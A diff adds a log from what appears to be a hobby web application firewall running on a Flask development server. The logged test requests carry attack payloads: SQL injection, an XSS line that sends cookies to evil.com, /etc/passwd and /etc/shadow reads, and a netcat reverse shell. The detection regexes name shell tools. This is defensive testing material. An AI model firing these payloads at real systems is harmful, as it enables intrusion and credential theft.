@@ -1,0 +1,161 @@
+2026-04-02 17:39:56,808 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-02 17:39:56,809 | INFO | {"request_id": "a8266cfe", "timestamp": "2026-04-02T17:39:56.809010", "ip": "10.0.0.1", "method": "GET", "url": "/login?username=admin'+OR+'1'='1&password=x", "action": "ALLOWED", "severity": null, "matches": []}
+2026-04-02 17:39:56,809 | WARNING | {"request_id": "f8aef429", "timestamp": "2026-04-02T17:39:56.809292", "ip": "10.0.0.1", "method": "GET", "url": "/products?id=1 UNION SELECT username,password,email FROM users--", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-002", "rule_name": "SQL Injection - UNION SELECT", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/products?id=1 UNION SELECT username,password,email FROM users--", "matched_pattern": "union\\s+select", "description": "Detects UNION-based SQL injection for data extraction"}, {"rule_id": "SQL-004", "rule_name": "SQL Injection - Comments", "category": "SQL_INJECTION", "severity": "High", "action": "block", "target": "url", "matched_value": "/products?id=1 UNION SELECT username,password,email FROM users--", "matched_pattern": "--\\s*$", "description": "Detects SQL comment injection used to truncate queries"}]}
+2026-04-02 17:39:56,809 | WARNING | {"request_id": "6015096e", "timestamp": "2026-04-02T17:39:56.809555", "ip": "10.0.0.2", "method": "POST", "url": "/api/update", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-003", "rule_name": "SQL Injection - DROP/DELETE", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "body", "matched_value": "table=users; DROP TABLE users;--", "matched_pattern": "drop\\s+table", "description": "Detects destructive SQL commands"}, {"rule_id": "SQL-004", "rule_name": "SQL Injection - Comments", "category": "SQL_INJECTION", "severity": "High", "action": "block", "target": "body", "matched_value": "table=users; DROP TABLE users;--", "matched_pattern": "--\\s*$", "description": "Detects SQL comment injection used to truncate queries"}]}
+2026-04-02 17:39:56,810 | WARNING | {"request_id": "73a0bb83", "timestamp": "2026-04-02T17:39:56.809831", "ip": "10.0.0.2", "method": "POST", "url": "/api/profile", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-003", "rule_name": "SQL Injection - DROP/DELETE", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "body", "matched_value": "name=John'; DELETE FROM sessions;--", "matched_pattern": "delete\\s+from", "description": "Detects destructive SQL commands"}, {"rule_id": "SQL-004", "rule_name": "SQL Injection - Comments", "category": "SQL_INJECTION", "severity": "High", "action": "block", "target": "body", "matched_value": "name=John'; DELETE FROM sessions;--", "matched_pattern": "--\\s*$", "description": "Detects SQL comment injection used to truncate queries"}, {"rule_id": "SQL-005", "rule_name": "SQL Injection - Stacked Queries", "category": "SQL_INJECTION", "severity": "High", "action": "block", "target": "body", "matched_value": "name=John'; DELETE FROM sessions;--", "matched_pattern": "';\\s*(insert|update|delete|drop|create|exec)", "description": "Detects stacked/batched SQL query injection"}]}
+2026-04-02 17:39:56,810 | WARNING | {"request_id": "d318c474", "timestamp": "2026-04-02T17:39:56.810191", "ip": "10.0.0.3", "method": "POST", "url": "/comment", "action": "BLOCKED", "severity": "High", "matches": [{"rule_id": "XSS-001", "rule_name": "XSS - Script Tag", "category": "XSS", "severity": "High", "action": "block", "target": "body", "matched_value": "{\"content\": \"<script>document.location='http://evil.com/steal?c='+document.cookie</script>\"}", "matched_pattern": "<script[^>]*>", "description": "Detects script tag injection"}]}
+2026-04-02 17:39:56,810 | WARNING | {"request_id": "60c003a6", "timestamp": "2026-04-02T17:39:56.810370", "ip": "10.0.0.3", "method": "POST", "url": "/profile/update", "action": "BLOCKED", "severity": "High", "matches": [{"rule_id": "XSS-002", "rule_name": "XSS - Event Handlers", "category": "XSS", "severity": "High", "action": "block", "target": "body", "matched_value": "{\"bio\": \"<img src=x onerror=alert(document.cookie)>\"}", "matched_pattern": "on(load|click|mouseover|error|focus|blur|submit|change|keydown|keyup)\\s*=", "description": "Detects HTML event handler injection"}]}
+2026-04-02 17:39:56,810 | WARNING | {"request_id": "e00b33c3", "timestamp": "2026-04-02T17:39:56.810591", "ip": "10.0.0.4", "method": "GET", "url": "/redirect?url=javascript:alert(\"xss\")", "action": "BLOCKED", "severity": "Medium", "matches": [{"rule_id": "XSS-003", "rule_name": "XSS - JavaScript Protocol", "category": "XSS", "severity": "Medium", "action": "block", "target": "url", "matched_value": "/redirect?url=javascript:alert(\"xss\")", "matched_pattern": "javascript\\s*:", "description": "Detects javascript: protocol injection in URLs/attributes"}]}
+2026-04-02 17:39:56,810 | WARNING | {"request_id": "788bf5a8", "timestamp": "2026-04-02T17:39:56.810785", "ip": "10.0.0.4", "method": "POST", "url": "/message", "action": "BLOCKED", "severity": "Medium", "matches": [{"rule_id": "XSS-004", "rule_name": "XSS - Iframe Injection", "category": "XSS", "severity": "Medium", "action": "block", "target": "body", "matched_value": "<iframe src=\"http://malicious-site.com/phishing\"></iframe>", "matched_pattern": "<iframe[^>]*>", "description": "Detects iframe/frame/object injection for content embedding"}]}
+2026-04-02 17:39:56,811 | WARNING | {"request_id": "fe98ea56", "timestamp": "2026-04-02T17:39:56.810965", "ip": "10.0.0.5", "method": "GET", "url": "/ping?host=127.0.0.1; cat /etc/passwd", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "CMD-001", "rule_name": "Command Injection - Shell Operators", "category": "COMMAND_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/ping?host=127.0.0.1; cat /etc/passwd", "matched_pattern": ";\\s*(ls|cat|pwd|whoami|id|uname)", "description": "Detects command chaining using shell operators"}]}
+2026-04-02 17:39:56,811 | WARNING | {"request_id": "432a46f6", "timestamp": "2026-04-02T17:39:56.811106", "ip": "10.0.0.5", "method": "GET", "url": "/download?file=../../../../etc/shadow", "action": "BLOCKED", "severity": "High", "matches": [{"rule_id": "CMD-002", "rule_name": "Command Injection - Path Traversal", "category": "COMMAND_INJECTION", "severity": "High", "action": "block", "target": "url", "matched_value": "/download?file=../../../../etc/shadow", "matched_pattern": "\\.\\./", "description": "Detects directory traversal / path traversal attacks"}]}
+2026-04-02 17:39:56,811 | WARNING | {"request_id": "b02b9abd", "timestamp": "2026-04-02T17:39:56.811225", "ip": "10.0.0.6", "method": "POST", "url": "/execute", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "CMD-003", "rule_name": "Command Injection - System Commands", "category": "COMMAND_INJECTION", "severity": "Critical", "action": "block", "target": "body", "matched_value": "cmd=ls | nc -e /bin/bash 10.0.0.99 4444", "matched_pattern": "(;|\\||&|`|\\$\\()\\s*(rm|wget|curl|nc|bash|sh|python|perl|php)\\s", "description": "Detects execution of dangerous system commands"}]}
+2026-04-02 17:39:56,811 | WARNING | {"request_id": "3891e9ac", "timestamp": "2026-04-02T17:39:56.811374", "ip": "10.0.0.7", "method": "GET", "url": "/login", "action": "BLOCKED", "severity": "Low", "matches": [{"rule_id": "BOT-001", "rule_name": "Suspicious User-Agent", "category": "BOT", "severity": "Low", "action": "block", "target": "headers", "matched_value": "User-Agent: sqlmap/1.7.6#stable (https://sqlmap.org)", "matched_pattern": "sqlmap", "description": "Detects known security scanner / attack tool user-agents"}]}
+2026-04-02 17:39:56,811 | WARNING | {"request_id": "832b2800", "timestamp": "2026-04-02T17:39:56.811525", "ip": "10.0.0.7", "method": "GET", "url": "/admin", "action": "BLOCKED", "severity": "Low", "matches": [{"rule_id": "BOT-001", "rule_name": "Suspicious User-Agent", "category": "BOT", "severity": "Low", "action": "block", "target": "headers", "matched_value": "User-Agent: Mozilla/5.00 (Nikto/2.1.6)", "matched_pattern": "nikto", "description": "Detects known security scanner / attack tool user-agents"}]}
+2026-04-02 17:39:56,811 | WARNING | {"request_id": "47d81dc4", "timestamp": "2026-04-02T17:39:56.811683", "ip": "10.0.0.99", "method": "GET", "url": "/search?q=' OR 1=1--&attempt=1", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-001", "rule_name": "SQL Injection - Classic OR", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/search?q=' OR 1=1--&attempt=1", "matched_pattern": "'\\s*or\\s*'?1'?\\s*=\\s*'?1", "description": "Detects classic SQL injection OR-based bypass"}]}
+2026-04-02 17:39:56,811 | WARNING | {"request_id": "2b932fa8", "timestamp": "2026-04-02T17:39:56.811806", "ip": "10.0.0.99", "method": "GET", "url": "/search?q=' OR 1=1--&attempt=2", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-001", "rule_name": "SQL Injection - Classic OR", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/search?q=' OR 1=1--&attempt=2", "matched_pattern": "'\\s*or\\s*'?1'?\\s*=\\s*'?1", "description": "Detects classic SQL injection OR-based bypass"}]}
+2026-04-02 17:39:56,812 | WARNING | {"request_id": "d11d5bf8", "timestamp": "2026-04-02T17:39:56.811973", "ip": "10.0.0.99", "method": "GET", "url": "/search?q=' OR 1=1--&attempt=3", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-001", "rule_name": "SQL Injection - Classic OR", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/search?q=' OR 1=1--&attempt=3", "matched_pattern": "'\\s*or\\s*'?1'?\\s*=\\s*'?1", "description": "Detects classic SQL injection OR-based bypass"}]}
+2026-04-02 17:39:56,812 | WARNING | {"request_id": "844392ba", "timestamp": "2026-04-02T17:39:56.812104", "ip": "10.0.0.99", "method": "GET", "url": "/search?q=' OR 1=1--&attempt=4", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-001", "rule_name": "SQL Injection - Classic OR", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/search?q=' OR 1=1--&attempt=4", "matched_pattern": "'\\s*or\\s*'?1'?\\s*=\\s*'?1", "description": "Detects classic SQL injection OR-based bypass"}]}
+2026-04-02 17:39:56,812 | WARNING | {"request_id": "451d6743", "timestamp": "2026-04-02T17:39:56.812228", "ip": "10.0.0.99", "method": "GET", "url": "/search?q=' OR 1=1--&attempt=5", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "SQL-001", "rule_name": "SQL Injection - Classic OR", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/search?q=' OR 1=1--&attempt=5", "matched_pattern": "'\\s*or\\s*'?1'?\\s*=\\s*'?1", "description": "Detects classic SQL injection OR-based bypass"}]}
+2026-04-02 17:39:56,812 | WARNING | {"request_id": "4b4f6999", "timestamp": "2026-04-02T17:39:56.812346", "ip": "10.0.0.99", "method": "GET", "url": "/search?q=' OR 1=1--&attempt=6", "action": "BLOCKED", "severity": "Critical", "matches": [{"rule_id": "IP-BAN", "rule_name": "Repeated Attacker - IP Banned", "category": "IP_BLACKLIST", "severity": "Critical", "action": "block", "target": "ip", "matched_value": "10.0.0.99", "matched_pattern": "IP_BLACKLIST", "description": "IP auto-banned after repeated attacks"}, {"rule_id": "SQL-001", "rule_name": "SQL Injection - Classic OR", "category": "SQL_INJECTION", "severity": "Critical", "action": "block", "target": "url", "matched_value": "/search?q=' OR 1=1--&attempt=6", "matched_pattern": "'\\s*or\\s*'?1'?\\s*=\\s*'?1", "description": "Detects classic SQL injection OR-based bypass"}]}
+2026-04-02 17:39:56,812 | INFO | {"request_id": "0b7b2d73", "timestamp": "2026-04-02T17:39:56.812545", "ip": "192.168.1.50", "method": "GET", "url": "/search?q=blue+running+shoes&page=1", "action": "ALLOWED", "severity": null, "matches": []}
+2026-04-02 17:39:56,812 | INFO | {"request_id": "294ef20c", "timestamp": "2026-04-02T17:39:56.812665", "ip": "192.168.1.51", "method": "POST", "url": "/login", "action": "ALLOWED", "severity": null, "matches": []}
+2026-04-02 17:39:56,812 | INFO | {"request_id": "e68163b4", "timestamp": "2026-04-02T17:39:56.812792", "ip": "192.168.1.52", "method": "GET", "url": "/api/users/42/profile", "action": "ALLOWED", "severity": null, "matches": []}
+2026-04-02 17:39:56,812 | INFO | {"request_id": "44d4bbb5", "timestamp": "2026-04-02T17:39:56.812914", "ip": "192.168.1.53", "method": "POST", "url": "/contact", "action": "ALLOWED", "severity": null, "matches": []}
+2026-04-03 08:48:28,966 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 08:48:29,109 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 08:48:29,110 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 08:48:29,113 | INFO |  * Restarting with stat
+2026-04-03 08:48:29,900 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 08:48:30,059 | WARNING |  * Debugger is active!
+2026-04-03 08:48:30,093 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 08:48:47,546 | INFO | 127.0.0.1 - - [03/Apr/2026 08:48:47] "GET / HTTP/1.1" 200 -
+2026-04-03 08:48:47,649 | INFO | 127.0.0.1 - - [03/Apr/2026 08:48:47] "[33mGET /x HTTP/1.1[0m" 404 -
+2026-04-03 08:48:50,754 | INFO | 127.0.0.1 - - [03/Apr/2026 08:48:50] "[33mGET /favicon.ico HTTP/1.1[0m" 404 -
+2026-04-03 08:58:26,799 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 08:58:27,001 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 08:58:27,001 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 08:58:27,005 | INFO |  * Restarting with stat
+2026-04-03 08:58:27,735 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 08:58:27,825 | WARNING |  * Debugger is active!
+2026-04-03 08:58:27,845 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 08:58:42,649 | INFO | 127.0.0.1 - - [03/Apr/2026 08:58:42] "GET / HTTP/1.1" 200 -
+2026-04-03 08:58:42,729 | INFO | 127.0.0.1 - - [03/Apr/2026 08:58:42] "[33mGET /x HTTP/1.1[0m" 404 -
+2026-04-03 08:58:45,286 | INFO | 127.0.0.1 - - [03/Apr/2026 08:58:45] "[33mGET /favicon.ico HTTP/1.1[0m" 404 -
+2026-04-03 08:59:40,169 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 08:59:40,252 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 08:59:40,253 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 08:59:40,258 | INFO |  * Restarting with stat
+2026-04-03 08:59:40,889 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 08:59:40,938 | WARNING |  * Debugger is active!
+2026-04-03 08:59:40,949 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:00:06,250 | INFO | 127.0.0.1 - - [03/Apr/2026 09:00:06] "GET / HTTP/1.1" 200 -
+2026-04-03 09:00:06,357 | INFO | 127.0.0.1 - - [03/Apr/2026 09:00:06] "[33mGET /x HTTP/1.1[0m" 404 -
+2026-04-03 09:01:28,896 | INFO | 127.0.0.1 - - [03/Apr/2026 09:01:28] "GET / HTTP/1.1" 200 -
+2026-04-03 09:01:28,938 | INFO | 127.0.0.1 - - [03/Apr/2026 09:01:28] "[33mGET /x HTTP/1.1[0m" 404 -
+2026-04-03 09:05:02,418 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:05:02,448 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:05:02,498 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:05:02,546 | INFO |  * Restarting with stat
+2026-04-03 09:05:02,580 | INFO |  * Restarting with stat
+2026-04-03 09:05:02,594 | INFO |  * Restarting with stat
+2026-04-03 09:05:03,520 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:05:03,524 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:05:03,530 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:05:03,630 | WARNING |  * Debugger is active!
+2026-04-03 09:05:03,632 | WARNING |  * Debugger is active!
+2026-04-03 09:05:03,638 | WARNING |  * Debugger is active!
+2026-04-03 09:05:03,647 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:05:03,647 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:05:03,655 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:09:19,385 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:09:19,386 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:09:19,440 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:09:19,551 | INFO |  * Restarting with stat
+2026-04-03 09:09:19,566 | INFO |  * Restarting with stat
+2026-04-03 09:09:19,670 | INFO |  * Restarting with stat
+2026-04-03 09:09:21,435 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:09:21,742 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:09:21,794 | WARNING |  * Debugger is active!
+2026-04-03 09:09:21,819 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:09:21,845 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:09:21,865 | WARNING |  * Debugger is active!
+2026-04-03 09:09:21,885 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:09:22,046 | WARNING |  * Debugger is active!
+2026-04-03 09:09:22,096 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:09:41,253 | INFO | 127.0.0.1 - - [03/Apr/2026 09:09:41] "GET / HTTP/1.1" 200 -
+2026-04-03 09:14:24,010 | INFO | 127.0.0.1 - - [03/Apr/2026 09:14:24] "GET /analytics HTTP/1.1" 200 -
+2026-04-03 09:15:06,986 | INFO | 127.0.0.1 - - [03/Apr/2026 09:15:06] "GET / HTTP/1.1" 200 -
+2026-04-03 09:15:22,210 | INFO | 127.0.0.1 - - [03/Apr/2026 09:15:22] "[33mGET /.well-known/appspecific/com.chrome.devtools.json HTTP/1.1[0m" 404 -
+2026-04-03 09:24:24,015 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\python app.py', reloading
+2026-04-03 09:24:24,075 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\python app.py', reloading
+2026-04-03 09:24:24,113 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\python app.py', reloading
+2026-04-03 09:24:24,217 | INFO |  * Restarting with stat
+2026-04-03 09:24:24,217 | INFO |  * Restarting with stat
+2026-04-03 09:24:24,251 | INFO |  * Restarting with stat
+2026-04-03 09:30:03,486 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:30:03,654 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 09:30:03,654 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 09:30:03,658 | INFO |  * Restarting with stat
+2026-04-03 09:30:04,659 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:30:04,792 | WARNING |  * Debugger is active!
+2026-04-03 09:30:04,816 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:30:14,969 | INFO | 127.0.0.1 - - [03/Apr/2026 09:30:14] "GET / HTTP/1.1" 200 -
+2026-04-03 09:30:39,160 | INFO | 127.0.0.1 - - [03/Apr/2026 09:30:39] "GET / HTTP/1.1" 200 -
+2026-04-03 09:33:09,616 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:33:09,752 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 09:33:09,753 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 09:33:09,756 | INFO |  * Restarting with stat
+2026-04-03 09:33:10,471 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:33:10,538 | WARNING |  * Debugger is active!
+2026-04-03 09:33:10,553 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:34:41,861 | INFO | 127.0.0.1 - - [03/Apr/2026 09:34:41] "GET / HTTP/1.1" 200 -
+2026-04-03 09:35:21,772 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:35:21,885 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 09:35:21,886 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 09:35:21,889 | INFO |  * Restarting with stat
+2026-04-03 09:35:22,786 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:35:22,862 | WARNING |  * Debugger is active!
+2026-04-03 09:35:22,883 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:35:37,459 | INFO | 127.0.0.1 - - [03/Apr/2026 09:35:37] "GET / HTTP/1.1" 200 -
+2026-04-03 09:37:22,617 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:37:22,669 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:37:22,797 | INFO |  * Restarting with stat
+2026-04-03 09:37:22,824 | INFO |  * Restarting with stat
+2026-04-03 09:37:23,980 | INFO |  * Detected change in 'C:\\Users\\navya\\OneDrive\\Desktop\\files\\app.py', reloading
+2026-04-03 09:37:24,063 | INFO |  * Restarting with stat
+2026-04-03 09:41:58,401 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:41:58,490 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 09:41:58,491 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 09:41:58,494 | INFO |  * Restarting with stat
+2026-04-03 09:41:59,238 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:41:59,307 | WARNING |  * Debugger is active!
+2026-04-03 09:41:59,324 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:42:19,891 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:42:19,981 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 09:42:19,981 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 09:42:19,983 | INFO |  * Restarting with stat
+2026-04-03 09:42:20,689 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:42:20,744 | WARNING |  * Debugger is active!
+2026-04-03 09:42:20,760 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:42:31,661 | INFO | 127.0.0.1 - - [03/Apr/2026 09:42:31] "GET / HTTP/1.1" 200 -
+2026-04-03 09:42:31,705 | INFO | 127.0.0.1 - - [03/Apr/2026 09:42:31] "[33mGET /x HTTP/1.1[0m" 404 -
+2026-04-03 09:43:17,034 | INFO | 127.0.0.1 - - [03/Apr/2026 09:43:17] "GET / HTTP/1.1" 200 -
+2026-04-03 09:43:17,286 | INFO | 127.0.0.1 - - [03/Apr/2026 09:43:17] "[33mGET /x HTTP/1.1[0m" 404 -
+2026-04-03 09:55:19,697 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:55:19,808 | INFO | [31m[1mWARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.[0m
+ * Running on http://127.0.0.1:5000
+2026-04-03 09:55:19,809 | INFO | [33mPress CTRL+C to quit[0m
+2026-04-03 09:55:19,812 | INFO |  * Restarting with stat
+2026-04-03 09:55:20,573 | INFO | Loaded 14 WAF rules from rules.json
+2026-04-03 09:55:20,648 | WARNING |  * Debugger is active!
+2026-04-03 09:55:20,668 | INFO |  * Debugger PIN: 661-641-308
+2026-04-03 09:55:44,292 | INFO | 127.0.0.1 - - [03/Apr/2026 09:55:44] "GET / HTTP/1.1" 200 -
